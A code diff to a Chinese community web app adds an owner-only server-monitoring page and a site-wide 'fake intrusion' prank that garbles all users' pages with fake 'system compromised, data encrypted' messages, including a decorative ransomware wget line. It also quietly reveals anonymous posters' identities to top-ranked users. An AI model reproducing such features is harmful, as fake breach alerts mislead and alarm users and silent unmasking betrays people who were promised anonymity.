@@ -310,6 +310,32 @@ input:disabled{opacity:.65;background:#eef1f4}
 @media (prefers-reduced-motion:reduce){
   *,*::before,*::after{animation-duration:.001ms!important;animation-iteration-count:1!important;transition-duration:.001ms!important}
 }
+
+/* ===== 服务器信息页 ===== */
+.srvwrap{display:flex;flex-direction:column;gap:11px;padding-bottom:20px}
+.srvcard{padding:14px;border-radius:18px}
+.srvhead{display:flex;align-items:center;justify-content:space-between;margin-bottom:8px;font-size:13.5px}
+.srvpulse{font-size:11px;color:#12b76a;font-weight:800}
+#srvCv{width:100%;height:260px;border-radius:14px;display:block;background:#050b14}
+.srvmeta{display:flex;justify-content:space-between;margin-top:8px;font-size:11px;color:var(--dim);word-break:break-all;gap:8px}
+.srvgrid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+.srvcell{padding:10px 8px;border-radius:14px;text-align:center}
+.srvcell .v{font-size:15px;font-weight:900}
+.srvcell .l{font-size:10.5px;color:var(--dim);margin-top:2px}
+.srvsec{font-size:12px;font-weight:800;color:var(--dim);margin-bottom:6px}
+.srvrows{font-size:12.5px;line-height:1.9;color:#33414f}
+.srvrows b{font-weight:800;color:#0f1419}
+.swbtn{width:50px;height:28px;border-radius:50px;border:none;background:#d5dbe3;position:relative;cursor:pointer;transition:.25s;flex:none}
+.swbtn i{position:absolute;top:3px;left:3px;width:22px;height:22px;border-radius:50%;background:#fff;transition:.25s var(--e);box-shadow:0 2px 6px rgba(0,0,0,.2)}
+.swbtn.on{background:#12b76a}
+.swbtn.on i{left:25px}
+/* ===== 假装入侵 ===== */
+#hackfx{position:fixed;inset:0;z-index:9990;pointer-events:none;overflow:hidden;background:radial-gradient(circle at 50% 30%,rgba(0,26,10,.55),rgba(0,6,2,.80))}
+#hackfx canvas{width:100%;height:100%;display:block;opacity:.92}
+.hkfloat{position:absolute;white-space:nowrap;font-family:ui-monospace,Consolas,monospace;color:#4dff7a;text-shadow:0 0 8px #19ff5a;opacity:.85;animation:hkfloat linear infinite}
+@keyframes hkfloat{0%{transform:translate(0,0)}50%{transform:translate(-14vw,6vh)}100%{transform:translate(0,0)}}
+.hkline{position:absolute;left:0;right:0;top:44%;text-align:center;font-family:ui-monospace,Consolas,monospace;font-size:15px;font-weight:900;color:#c9ffd8;letter-spacing:1px;text-shadow:0 0 12px #19ff5a;animation:hkflick 1.6s steps(2) infinite}
+@keyframes hkflick{0%,100%{opacity:1}50%{opacity:.35}}
 </style>
 </head>
 <body>
@@ -459,10 +485,17 @@ async markRead(peer){try{await sb.from('messages').update({read_at:new Date().to
 async reportDevice(){if(!S.user)return false;try{const r=await sb.rpc('hd_report_device',{p_code:webDevCode(),p_name:webDevName(),p_platform:'web',p_version:'web'});if(r.error)return false;const d=r.data;const banned=(d&&typeof d==='object')?!!d.banned:d===true;if(banned){try{await sb.auth.signOut()}catch(e){};S.user=null;S.bannedMsg='这台设备已被管理员封禁，换一台设备或联系管理员';return true}return false}catch(e){return false}},
 async listDevices(){try{const{data,error}=await sb.from('devices').select('*').order('last_seen',{ascending:false}).limit(500);if(error)return[];return data||[]}catch(e){return[]}},
 async setDeviceBanned(code,b){try{const{data,error}=await sb.rpc('hd_set_device_banned',{p_code:code,p_banned:!!b});return !error}catch(e){return false}},
-async deviceBanned(){try{const r=await sb.rpc('hd_device_banned',{p_code:webDevCode()});if(r.error)return false;return r.data===true}catch(e){return false}}
+async deviceBanned(){try{const r=await sb.rpc('hd_device_banned',{p_code:webDevCode()});if(r.error)return false;return r.data===true}catch(e){return false}},
+/** 服务器实时信息（补丁 12 的 hd_server_stats，站主/管理员可调） */
+async serverStats(){const t0=performance.now();const{data,error}=await sb.rpc('hd_server_stats',{});if(error)throw new Error(/forbidden|permission/i.test(error.message||'')?'没有权限看看服务器（先跑补丁 12）':Q(error.message));return{data:data||{},ms:Math.round(performance.now()-t0)}},
+/** 全局开关（假装入侵等）；读不到返回 null */
+async getFlag(k){try{const r=await sb.rpc('hd_get_flag',{p_key:k});if(r.error)return null;return r.data===true}catch(e){return null}},
+async setFlag(k,v){try{const r=await sb.rpc('hd_set_flag',{p_key:k,p_enabled:!!v});if(r.error){toast(/forbidden/i.test(r.error.message||'')?'只有管理员/站主能切换':(r.error.message||'切换失败'));return false}return true}catch(e){return false}},
+/** 用 DoH 解析服务器 IP（浏览器自己查不了 DNS） */
+async resolveIp(host){for(const u of ['https://dns.google/resolve?name='+encodeURIComponent(host)+'&type=A','https://cloudflare-dns.com/dns-query?name='+encodeURIComponent(host)+'&type=A']){try{const r=await fetch(u,{headers:{Accept:'application/json'}});const j=await r.json();const a=(j.Answer||[]).filter(x=>x.type===1&&x.data).map(x=>x.data);if(a.length)return a[0]}catch(e){}}return''}
 };
 
-const S={user:null,page:'feed',tab:'login',posts:[],profiles:{},people:[],realNames:{},products:[],users:[],msgs:[],chat:null,userPage:null,compose:null,prodForm:null,prodView:null,view:null,comments:[],adminQ:'',prodCat:'全部',pending:0,mini:null,feedQ:'',feedFilter:'全部',tree:false,treeWishes:[],treeAdd:false,treeOrn:'santa',treeBody:'',treeView:null,treeOwnerId:'',treeOwnerName:'',treePick:false,treeScene:'ice',treeShot:false,treeLock:false,_treeIn:false,filterOpen:null,devices:[],devicesLoaded:false,bannedMsg:''};
+const S={user:null,page:'feed',tab:'login',posts:[],profiles:{},people:[],realNames:{},products:[],users:[],msgs:[],chat:null,userPage:null,compose:null,prodForm:null,prodView:null,view:null,comments:[],adminQ:'',prodCat:'全部',pending:0,mini:null,feedQ:'',feedFilter:'全部',tree:false,treeWishes:[],treeAdd:false,treeOrn:'santa',treeBody:'',treeView:null,treeOwnerId:'',treeOwnerName:'',treePick:false,treeScene:'ice',treeShot:false,treeLock:false,_treeIn:false,filterOpen:null,devices:[],devicesLoaded:false,bannedMsg:'',hack:false};
 const TITLES={'7891king':[{t:'♛ 站主',s:'owner'},{t:'管理员',s:'admin'},{t:'作者',s:'author'},{t:'SSSVIP',s:'svip'}],'骆真权':[{t:'管理员',s:'admin'}],'8045':[{t:'老乐',s:'admin'}],'带土':[{t:'农村人',s:'admin'}],'丁涛':[{t:'玻璃纤维',s:'admin'}],'谭力玮':[{t:'管理员',s:'admin'}],'xujingfeng00':[{t:'实名制上网第一人',s:'svip'}]};
 
 /* ===== 登录设备 / 机器码（网页端按浏览器指纹算机器码：清缓存、换账号都不变） ===== */
@@ -550,7 +583,7 @@ function mediaHTML(p){
  return `<div class="nine">${imgs.slice(0,9).map(u=>`<div class="nc"><img src="${esc(u)}" loading="lazy"></div>`).join('')}</div>`}
 
 /** 匿名帖：别人只看到「匿名同学」，头像和名字都点不进主页 */
-function hideAuthorOf(p){return !!p.anonymous&&p.author_id!==S.user.id}
+function hideAuthorOf(p){return !!p.anonymous&&p.author_id!==S.user.id&&myRank()<3}
 function authorHTML(p,cls,act){
  const hide=hideAuthorOf(p),name=hide?'匿名同学':p.author_name;
  return avaHTML(name,hide?'':avatarOf(p.author_id),cls||'',hide?'':(act||''),p.author_id)}
@@ -563,7 +596,7 @@ function postHTML(p,i){const liked=(p.likes||[]).indexOf(S.user.id)>-1,can=myRan
 const pop=S._like===p.id&&liked;
 const lock=p.internal?'<i class="bd bd-lock">仅内部</i>':'';
 const hide=hideAuthorOf(p),shown=hide?'匿名同学':p.author_name;
-const anon=p.anonymous?`<i class="anon ${hide?'':'mine'}">${hide?'匿名':'我匿名的'}</i>`:'';
+const mine=p.author_id===S.user.id;const anon=p.anonymous?`<i class="anon ${(!hide&&mine)?'mine':''}">${(!hide&&mine)?'我匿名的':'匿名'}</i>`:'';
 return `<article class="post" style="animation-delay:${Math.min(i*.04,.3)}s">${authorHTML(p,'','open')}
 <div class="pc"><div class="prow"><b ${hide?'':'data-act="openUser" data-id="'+esc(p.author_id)+'"'} style="cursor:${hide?'default':'pointer'}">${esc(shown)}${anon}${hide?'':badgesHTML(p.author_name)}${lock}</b><time>· ${ago(p.created_at)}</time>${p.pinned?'<span class="bd bd-owner" style="margin-left:auto">置顶</span>':''}</div>
 ${p.title?`<div class="ptitle">${nl(p.title)}</div>`:''}${p.body?`<div class="ptext">${nl(p.body)}</div>`:''}${mediaHTML(p)}
@@ -781,6 +814,7 @@ function profileBody(u,isMe){const ps=visiblePosts().filter(p=>p.author_id===u.i
 
 function meHTML(){const u=S.user;
  const menu=[
+  myRank()>=3?`<div class="mrow" data-act="go" data-id="server"><div class="ic">🖥️</div><div style="flex:1"><b>服务器信息</b><small>实时监控 · IP · 假装入侵开关</small></div><div class="arrow">›</div></div>`:'',
   isAdmin()?`<div class="mrow" data-act="go" data-id="admin"><div class="ic">🛡️</div><div style="flex:1"><b>管理后台</b><small>${S.pending>0?S.pending+' 个待审核':'审核、封禁、发放管理员'}</small></div><div class="arrow">›</div></div>`:'',
   `<div class="mrow" data-act="miniRename"><div class="ic">✏️</div><div style="flex:1"><b>修改用户名</b><small>现在叫「${esc(u.username)}」</small></div><div class="arrow">›</div></div>`,
   `<div class="mrow" data-act="miniBio"><div class="ic">📝</div><div style="flex:1"><b>个人简介</b><small>${esc(u.bio||'还没写，点一下写两句')}</small></div><div class="arrow">›</div></div>`,
@@ -788,6 +822,184 @@ function meHTML(){const u=S.user;
   `<div class="mrow" data-act="logout"><div class="ic">🚪</div><div style="flex:1"><b style="color:#e0245e">退出登录</b><small></small></div><div class="arrow">›</div></div>`
  ].join('');
  return profileBody(u,true)+`<div class="glass" style="border-radius:18px;padding:6px 14px;margin-top:2px">${menu}</div>`}
+
+
+/* ===== 服务器信息页（站主 / 作者可见）：实时拉 hd_server_stats，画一台会动的服务器 ===== */
+const _srv={hist:[],lat:0,tps:0,conns:0,load:0,down:false,ip:'',last:null,timer:0,raf:0};
+function srvCell(l,id,v){return `<div class="srvcell glass"><div class="v" id="${id}">${v}</div><div class="l">${l}</div></div>`}
+function srvSet(id,v){const e=document.getElementById(id);if(e)e.textContent=v}
+function srvFmtUp(s){s=Math.max(0,s|0);const d=Math.floor(s/86400),h=Math.floor(s%86400/3600),m=Math.floor(s%3600/60);return d?d+'天'+h+'时':h?h+'时'+m+'分':m+'分'+(s%60)+'秒'}
+function serverHTML(){
+ return `<div class="srvwrap">
+ <div class="srvcard glass">
+  <div class="srvhead"><b>海东内网 · 主服务器</b><span id="srvPulse" class="srvpulse">● 在线</span></div>
+  <canvas id="srvCv"></canvas>
+  <div class="srvmeta"><span>${esc(CFG.SUPABASE_URL.replace('https://',''))}</span><span id="srvIp">IP 解析中…</span></div>
+ </div>
+ <div class="srvgrid">${srvCell('响应延迟','srvMs','—')}${srvCell('每秒事务','srvTps','—')}${srvCell('数据库大小','srvSize','—')}${srvCell('连接数','srvConns','—')}${srvCell('缓存命中','srvHit','—')}${srvCell('已运行','srvUp','—')}</div>
+ <div class="srvcard glass" style="padding:14px 16px"><div class="srvsec">数据库行数</div><div id="srvRows" class="srvrows">读取中…</div></div>
+ <div class="srvcard glass" style="padding:14px 16px"><div class="srvsec">内核 / 版本</div><div id="srvVer" class="srvrows">—</div></div>
+ <div class="srvcard glass" style="padding:14px 16px;display:flex;align-items:center;gap:12px">
+  <div style="flex:1"><b style="font-size:14px">假装入侵</b><div style="font-size:11.5px;color:var(--dim);margin-top:2px">打开后，网站和 App 的所有人都会看到：全站乱码 + 黑客绿黑字符雨</div></div>
+  <button id="hackSw" class="swbtn ${S.hack?'on':''}" data-act="hackToggle" aria-label="假装入侵开关"><i></i></button>
+ </div>
+ <div style="font-size:11px;color:var(--dim);text-align:center;padding:2px 0 8px">每 4 秒从 Supabase 实时拉取 · 与 project/ehzkgcoyvmdddowcjdkc 同源</div>
+ </div>`
+}
+async function srvPull(){
+ try{
+  const r=await api.serverStats(),d=r.data||{},now=Date.now();
+  let tps=-1;
+  if(_srv.last&&now>_srv.last.t)tps=Math.max(0,(Number(d.xact||0)-_srv.last.x)*1000/(now-_srv.last.t));
+  _srv.last={x:Number(d.xact||0),t:now};
+  const hit=Number(d.blks_hit||0),rd=Number(d.blks_read||0);
+  _srv.lat=r.ms;_srv.tps=Math.max(0,tps);_srv.conns=Number(d.conns||0);_srv.down=false;
+  _srv.load=Math.min(1,r.ms/800+_srv.tps/50+_srv.conns/40);
+  _srv.hist.push(r.ms);if(_srv.hist.length>56)_srv.hist.shift();
+  srvSet('srvMs',r.ms+' ms');
+  srvSet('srvTps',tps<0?'—':tps.toFixed(1));
+  srvSet('srvSize',(Number(d.db_size||0)/1048576).toFixed(2)+' MB');
+  srvSet('srvConns',String(d.conns||0));
+  srvSet('srvHit',(hit+rd>0?(hit*100/(hit+rd)).toFixed(1):'100')+'%');
+  srvSet('srvUp',srvFmtUp(d.uptime_sec||0));
+  const p=document.getElementById('srvPulse');if(p){p.textContent='● 在线';p.style.color='#12b76a'}
+  const rows=document.getElementById('srvRows');if(rows)rows.innerHTML=`帖子 <b>${d.posts||0}</b> · 用户 <b>${d.users||0}</b> · 评论 <b>${d.comments||0}</b> · 点赞 <b>${d.likes||0}</b> · 私聊 <b>${d.messages||0}</b> · 产品 <b>${d.products||0}</b> · 设备 <b>${d.devices||0}</b> · 祝福 <b>${d.tree_wishes||0}</b> · 设备黑名单 <b>${d.device_bans||0}</b>`;
+  const ver=document.getElementById('srvVer');if(ver)ver.innerHTML=`PostgreSQL <b>${esc(d.version||'—')}</b> · 服务器时间 <b>${esc(String(d.now||'').replace('T',' ').slice(0,19))}</b>`;
+ }catch(e){
+  _srv.down=true;_srv.lat=0;_srv.tps=0;_srv.conns=0;_srv.load=0;
+  const p=document.getElementById('srvPulse');if(p){p.textContent='● 离线 / '+(e.message||'读取失败');p.style.color='#e0245e'}
+ }
+}
+async function srvIp(){
+ if(_srv.ip){srvSet('srvIp','IP '+_srv.ip);return}
+ srvSet('srvIp','IP 解析中…');
+ const ip=await api.resolveIp(CFG.SUPABASE_URL.replace('https://','').split('/')[0]);
+ _srv.ip=ip||'';srvSet('srvIp','IP '+(ip||'解析失败'));
+}
+function srvDraw(){
+ const cv=document.getElementById('srvCv');if(!cv)return;
+ const ctx=cv.getContext('2d');
+ const t0=performance.now();
+ const loop=(t)=>{
+  if(!_srv.raf||document.getElementById('srvCv')!==cv)return;
+  const dpr=Math.min(2,window.devicePixelRatio||1);
+  const W=Math.round(cv.clientWidth*dpr),H=Math.round(cv.clientHeight*dpr);
+  if(cv.width!==W||cv.height!==H){cv.width=W;cv.height=H}
+  const w=cv.clientWidth,h=cv.clientHeight;
+  ctx.setTransform(dpr,0,0,dpr,0,0);
+  const tt=(t-t0)/1000,load=_srv.load;
+  ctx.clearRect(0,0,w,h);
+  const g=ctx.createLinearGradient(0,0,0,h);g.addColorStop(0,'#071a12');g.addColorStop(1,'#03080c');
+  ctx.fillStyle=g;ctx.fillRect(0,0,w,h);
+  ctx.strokeStyle='rgba(40,255,120,.07)';ctx.lineWidth=1;
+  for(let x=0;x<w;x+=24){ctx.beginPath();ctx.moveTo(x,0);ctx.lineTo(x,h);ctx.stroke()}
+  for(let y=0;y<h;y+=24){ctx.beginPath();ctx.moveTo(0,y);ctx.lineTo(w,y);ctx.stroke()}
+  const rx=12,ry=10,rw=w-24,rh=h-52;
+  ctx.fillStyle='#0b1622';ctx.strokeStyle='rgba(80,255,150,.35)';ctx.lineWidth=1.5;
+  ctx.beginPath();ctx.roundRect(rx,ry,rw,rh,10);ctx.fill();ctx.stroke();
+  const units=['NODE-01 · API','NODE-02 · DB','NODE-03 · STORAGE','NODE-04 · EDGE'];
+  const uh=(rh-16)/4;
+  for(let u=0;u<4;u++){
+   const y=ry+8+u*uh;
+   ctx.fillStyle='#101f2e';ctx.strokeStyle='rgba(90,140,180,.35)';ctx.lineWidth=1;
+   ctx.beginPath();ctx.roundRect(rx+8,y+2,rw-16,uh-6,6);ctx.fill();ctx.stroke();
+   for(let k=0;k<6;k++){
+    const blink=Math.sin(tt*(2.4+load*10)+u*1.7+k*0.9)>0.1+0.15*k;
+    ctx.fillStyle=blink?(k===0?'#39ff7a':(k===1?'#ffd23f':'#1d9bf0')):'rgba(60,90,80,.35)';
+    ctx.beginPath();ctx.arc(rx+22+k*13,y+uh/2-4,3,0,6.283);ctx.fill();
+   }
+   ctx.fillStyle='rgba(120,160,200,.16)';
+   for(let k=0;k<5;k++)ctx.fillRect(rx+110+k*22,y+uh/2-9,15,12);
+   const fx=rx+rw-34,fy=y+uh/2-4,fr=11;
+   const ang=tt*(3+load*18)+u;
+   ctx.save();ctx.translate(fx,fy);ctx.rotate(ang);
+   ctx.strokeStyle='rgba(110,255,170,.75)';ctx.lineWidth=2;
+   for(let b=0;b<4;b++){ctx.rotate(Math.PI/2);ctx.beginPath();ctx.moveTo(0,0);ctx.lineTo(0,-fr);ctx.stroke()}
+   ctx.restore();
+   ctx.font='10px ui-monospace,monospace';ctx.fillStyle='rgba(160,220,190,.75)';ctx.textAlign='left';
+   ctx.fillText(units[u],rx+22,y+uh-10);
+  }
+  ctx.strokeStyle='#2dff7a';ctx.lineWidth=2;ctx.beginPath();
+  const hist=_srv.hist.length?_srv.hist:[0],maxV=Math.max(200,...hist);
+  hist.forEach((v,i)=>{const x=14+i*(w-28)/Math.max(1,hist.length-1),y=h-14-(v/maxV)*30;i?ctx.lineTo(x,y):ctx.moveTo(x,y)});
+  ctx.stroke();
+  ctx.fillStyle='rgba(45,255,122,.85)';ctx.font='10px ui-monospace,monospace';ctx.textAlign='left';
+  ctx.fillText('LATENCY '+(_srv.lat||0)+'ms · TPS '+(_srv.tps||0).toFixed(1)+' · CONN '+(_srv.conns||0),14,h-3);
+  _srv.raf=requestAnimationFrame(loop);
+ };
+ _srv.raf=requestAnimationFrame(loop);
+}
+function stopServerPage(){if(_srv.timer){clearInterval(_srv.timer);_srv.timer=0}if(_srv.raf){cancelAnimationFrame(_srv.raf);_srv.raf=0}}
+function initServerPage(){
+ stopServerPage();_srv.last=null;_srv.hist=[];
+ if(!document.getElementById('srvCv'))return;
+ _srv.raf=1;
+ srvPull();srvIp();
+ _srv.timer=setInterval(srvPull,4000);
+ srvDraw();
+}
+
+/* ===== 假装入侵：全站开关（app_flags.fake_intrusion），打开后所有人页面变乱码 + 黑客绿黑字符雨 ===== */
+const HK_POOL='01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン█▓▒░#$%&@!?<>/\\|=+*~^';
+const HK_MAP={};
+function hackMoji(s){
+ let out='';for(const ch of String(s)){const code=ch.codePointAt(0);
+  if(ch==='\n'||ch==='\r'||ch==='\t'||ch===' '){out+=ch;continue}
+  let r=HK_MAP[code];
+  if(r===undefined){const a=Math.imul(code,2654435761)>>>0;const b=(Math.imul((a^(a>>>15))>>>0,2246822519)^(a>>>13))>>>0;r=HK_POOL[b%HK_POOL.length]+(code>127?HK_POOL[(b>>>8)%HK_POOL.length]:'');HK_MAP[code]=r}
+  out+=r}
+ return out;
+}
+function hackify(root){
+ if(!root||!S.hack)return;
+ const w=document.createTreeWalker(root,NodeFilter.SHOW_TEXT,null,false);const arr=[];let n;
+ while((n=w.nextNode()))arr.push(n);
+ for(const t of arr){const p=t.parentElement;if(!p||p.closest('#hackfx'))continue;const tag=p.tagName;if(tag==='SCRIPT'||tag==='STYLE'||tag==='TEXTAREA'||tag==='OPTION')continue;if(t._hk)continue;t._hk=1;t.nodeValue=hackMoji(t.nodeValue)}
+}
+function hackifyAll(){if(!S.hack)return;hackify(document.getElementById('app'));hackify(document.getElementById('modal'))}
+let _hkRaf=0,_hkOn=false;
+function hackFxOn(){
+ if(_hkOn)return;_hkOn=true;
+ const d=document.createElement('div');d.id='hackfx';
+ let fl='';
+ const words=['ACCESS DENIED','SYSTEM COMPROMISED','0xDEADBEEF','入侵成功 · 数据已加密','SELECT * FROM users','01001000 01000001 01000011 01001011','kernel panic','root@haidong:~# wget http://evil/ransom.sh','ERROR 0xC000021A','ssh root@10.0.0.1'];
+ for(let i=0;i<10;i++){const wd=words[i%words.length];fl+=`<span class="hkfloat" style="left:${(Math.random()*78).toFixed(0)}vw;top:${(Math.random()*88).toFixed(0)}vh;font-size:${(11+Math.random()*18).toFixed(0)}px;animation-duration:${(6+Math.random()*10).toFixed(1)}s;animation-delay:-${(Math.random()*8).toFixed(1)}s">${esc(hackMoji(wd))}</span>`}
+ d.innerHTML=`<canvas id="hackcv"></canvas>${fl}<div class="hkline">[ SYSTEM COMPROMISED ] 入侵成功 · 数据已加密 · 0xDEADBEEF</div>`;
+ document.body.appendChild(d);
+ const cv=d.querySelector('canvas');const ctx=cv.getContext('2d');
+ const dpr=Math.min(2,window.devicePixelRatio||1);
+ cv.width=innerWidth*dpr;cv.height=innerHeight*dpr;
+ const cols=Math.floor(innerWidth/16);const drops=[];const sp=[];
+ for(let i=0;i<cols;i++){drops.push(Math.random()*40);sp.push(0.5+Math.random()*0.9)}
+ let last=0;
+ const step=(t)=>{
+  if(!_hkOn)return;
+  if(t-last>33){
+   last=t;const W=cv.width,H=cv.height;
+   ctx.fillStyle='rgba(0,10,3,0.20)';ctx.fillRect(0,0,W,H);
+   ctx.font=Math.round(15*dpr)+'px monospace';ctx.textAlign='left';
+   for(let i=0;i<cols;i++){
+    const ch=HK_POOL[Math.floor(Math.random()*HK_POOL.length)];
+    const x=i*16*dpr,y=drops[i]*18*dpr;
+    ctx.fillStyle=Math.random()<0.12?'#d8ffe2':'#19ff5a';
+    ctx.fillText(ch,x,y);
+    drops[i]+=sp[i];
+    if(y>H&&Math.random()>0.972)drops[i]=0;
+   }
+  }
+  _hkRaf=requestAnimationFrame(step);
+ };
+ _hkRaf=requestAnimationFrame(step);
+}
+function hackFxOff(){_hkOn=false;if(_hkRaf){cancelAnimationFrame(_hkRaf);_hkRaf=0}const d=document.getElementById('hackfx');if(d)d.remove()}
+function applyHack(){
+ if(S.hack){hackFxOn();hackifyAll();document.body.classList.add('hacked')}
+ else{hackFxOff();document.body.classList.remove('hacked');if(S.user){render();renderModal()}else{render()}}
+}
+async function pollFlag(){
+ const h=await api.getFlag('fake_intrusion');if(h===null)return;
+ if(h!==S.hack){S.hack=h;applyHack()}
+}
 
 function userPageHTML(){const u=(S.people||[]).find(x=>x.id===S.userPage);
  if(!u)return '<div class="empty glass" style="border-radius:18px">没找到这个人的资料</div>';
@@ -827,9 +1039,9 @@ ${myRank()>=2?`<div class="field" style="background:#f3f0ff;border-radius:14px;p
 function viewHTML(){const p=S.posts.find(x=>x.id===S.view);if(!p)return'';
 const liked=(p.likes||[]).indexOf(S.user.id)>-1;
 const hide=hideAuthorOf(p),shown=hide?'匿名同学':p.author_name;
-const anon=p.anonymous?`<i class="anon ${hide?'':'mine'}">${hide?'匿名':'我匿名的'}</i>`:'';
-const cs=S.comments.map(c=>{const ch=!!c.anonymous&&c.author_id!==S.user.id,cn=ch?'匿名同学':c.author_name;
- return `<div class="cmt">${avaHTML(cn,ch?'':avatarOf(c.author_id),'sm')}<div class="cb"><b>${esc(cn)}${c.anonymous?`<i class="anon ${ch?'':'mine'}">${ch?'匿名':'我匿名的'}</i>`:''}${ch?'':badgesHTML(c.author_name)}</b> <time>${ago(c.created_at)}</time><p>${nl(c.body)}</p></div>${(c.author_id===S.user.id||myRank()>=2)?`<button class="btn mini ghost" data-act="del-cmt" data-id="${c.id}">删</button>`:''}</div>`}).join('');
+const mine=p.author_id===S.user.id;const anon=p.anonymous?`<i class="anon ${(!hide&&mine)?'mine':''}">${(!hide&&mine)?'我匿名的':'匿名'}</i>`:'';
+const cs=S.comments.map(c=>{const ch=!!c.anonymous&&c.author_id!==S.user.id&&myRank()<3,cn=ch?'匿名同学':c.author_name;
+ return `<div class="cmt">${avaHTML(cn,ch?'':avatarOf(c.author_id),'sm')}<div class="cb"><b>${esc(cn)}${c.anonymous?`<i class="anon ${(!ch&&c.author_id===S.user.id)?'mine':''}">${(!ch&&c.author_id===S.user.id)?'我匿名的':'匿名'}</i>`:''}${ch?'':badgesHTML(c.author_name)}</b> <time>${ago(c.created_at)}</time><p>${nl(c.body)}</p></div>${(c.author_id===S.user.id||myRank()>=2)?`<button class="btn mini ghost" data-act="del-cmt" data-id="${c.id}">删</button>`:''}</div>`}).join('');
 return `<div class="mask" data-act="close-modal"><div class="sheet glass" data-stop="1">
 <div style="display:flex;align-items:center;gap:9px;margin-bottom:12px">${authorHTML(p,'lg','open')}<div style="flex:1;min-width:0"><b style="font-size:15px">${esc(shown)}${anon}${hide?'':badgesHTML(p.author_name)}${p.internal?'<i class="bd bd-lock">仅内部</i>':''}</b><div style="font-size:11.5px;color:var(--dim)">${ago(p.created_at)}</div></div><button class="btn mini" data-act="close-modal">关闭</button></div>
 ${p.title?`<div class="ptitle" style="font-size:18px">${nl(p.title)}</div>`:''}${p.body?`<div class="ptext">${nl(p.body)}</div>`:''}${mediaHTML(p)}
@@ -877,20 +1089,21 @@ ${isReal?'<div class="hint" style="text-align:left;margin:0 0 10px">只有管理
 
 function renderModal(){const m=$('#modal');
 if(S.filterOpen)m.innerHTML=filterSheetHTML();else if(S.compose)m.innerHTML=composerHTML();else if(S.view)m.innerHTML=viewHTML();else if(S.prodForm)m.innerHTML=prodFormHTML();else if(S.prodView)m.innerHTML=prodDetailSafe();else if(S.mini)m.innerHTML=miniHTML();else m.innerHTML='';
-document.body.classList.toggle('lock',!!(S.filterOpen||S.compose||S.view||S.prodForm||S.prodView||S.mini))}
+document.body.classList.toggle('lock',!!(S.filterOpen||S.compose||S.view||S.prodForm||S.prodView||S.mini));if(S.hack)hackifyAll()}
 function prodDetailSafe(){try{return prodViewHTML()}catch(e){return''}}
 
-function headerHTML(){const back=(S.page==='admin'||S.page==='user');
-return `<header class="thead">${back?'<button class="backbtn" data-act="back">‹</button>':''}<div class="tname">${back?(S.page==='admin'?'管理后台':'个人主页'):esc(CFG.SITE)}</div><div class="spacer"></div><button class="xmasbtn" data-act="treeOpen"><i><img src="${TREE_ICON}" alt=""></i>圣诞树</button><button data-act="go" data-id="me" style="border:none;background:none;padding:0;cursor:pointer">${avaHTML(S.user.username,S.user.avatar,'sm')}</button></header>`}
+function headerHTML(){const back=(S.page==='admin'||S.page==='user'||S.page==='server');
+return `<header class="thead">${back?'<button class="backbtn" data-act="back">‹</button>':''}<div class="tname">${back?(S.page==='admin'?'管理后台':S.page==='server'?'服务器信息':'个人主页'):esc(CFG.SITE)}</div><div class="spacer"></div><button class="xmasbtn" data-act="treeOpen"><i><img src="${TREE_ICON}" alt=""></i>圣诞树</button><button data-act="go" data-id="me" style="border:none;background:none;padding:0;cursor:pointer">${avaHTML(S.user.username,S.user.avatar,'sm')}</button></header>`}
 
 function render(){const a=$('#app');
 if(!sb){a.innerHTML='<div style="padding:40px;color:#c0392b;font-size:14px">Supabase 库没加载成功，请刷新页面或换网络</div>';return}
 if(!S.user){a.innerHTML=authHTML();renderModal();return}
 if(S.user.status!=='approved'||myRank()===0){a.innerHTML=gateHTML();renderModal();return}
 if(S.page==='admin'&&myRank()<2)S.page='me';
+if(S.page==='server'&&myRank()<3)S.page='me';
 const changed=(S._lastPage!==S.page)||!S._painted;
 S._lastPage=S.page;S._painted=true;
-const body=S.page==='products'?productsHTML():S.page==='chat'?chatHTML():S.page==='admin'?adminHTML():S.page==='user'?userPageHTML():S.page==='me'?meHTML():feedHTML();
+const body=S.page==='server'?serverHTML():S.page==='products'?productsHTML():S.page==='chat'?chatHTML():S.page==='admin'?adminHTML():S.page==='user'?userPageHTML():S.page==='me'?meHTML():feedHTML();
 const hideNav=(S.page==='chat'&&!!S.chat);
 a.innerHTML=headerHTML()+`<main class="wrap2 ${changed?'pgin':''}" style="${hideNav?'padding-bottom:22px':''}">${isMuted()?'<div class="notice">你正在被禁言，暂时不能发帖和评论。</div>':''}${body}</main>`+navHTML()+(S.tree?treeHTML():'');
 if(changed){const pg=a.querySelector('main.pgin');if(pg)setTimeout(()=>pg.classList.remove('pgin'),1200)}
@@ -898,6 +1111,8 @@ if(S.tree)bindTreeSwipe();
 document.body.classList.toggle('lock',!!(S.compose||S.view||S.prodForm||S.prodView||S.mini||S.tree));
 renderModal();
 if(changed)window.scrollTo(0,0);
+if(S.page==='server')initServerPage();else stopServerPage();
+if(S.hack){hackFxOn();hackifyAll()}
 const box=$('#msgs');if(box)box.scrollTop=box.scrollHeight}
 
 function paintDot(){/* 导航红点由整页重绘负责 */}
@@ -922,6 +1137,7 @@ if(act==='go'){S.page=id;
  if(id==='admin'&&myRank()>=2){try{S.users=await api.listUsers();S.pending=S.users.filter(u=>(u.status||'approved')==='pending').length;if(myRank()>=2)S.realNames=await api.listRealNames();S.devices=await api.listDevices()}catch(e){toast(e.message)}}
  if(id==='chat'){await loadMsgs()}
  render();return}
+if(act==='hackToggle'){if(myRank()<2)return toast('权限不足');const want=!S.hack;if(t.disabled)return;t.disabled=true;const ok=await api.setFlag('fake_intrusion',want);t.disabled=false;if(!ok)return;S.hack=want;applyHack();if(S.page==='server')render();toast(want?'假装入侵已开启：所有人打开都是乱码':'已关闭假装入侵');return}
 if(act==='compose'){if(isMuted())return toast('正在禁言中，不能发帖');S.compose={id:null};renderModal();return}
 if(act==='edit'){S.compose={id};renderModal();return}
 if(act==='close-modal'){S.compose=null;S.view=null;S.prodForm=null;S.prodView=null;S.mini=null;renderModal();return}
@@ -1102,6 +1318,8 @@ document.addEventListener('keydown',e=>{if(e.key==='Escape'){
     else{await loadPosts();await loadProducts();await loadMsgs();if(myRank()>=2)S.pending=await api.countPending()}}}
  }catch(e){}
  render();
+ pollFlag();
+ setInterval(pollFlag,5000);
  setInterval(async()=>{
   if(!S.user||myRank()===0)return;
   // 每 15 秒顺手查一下这台设备有没有被管理员封禁
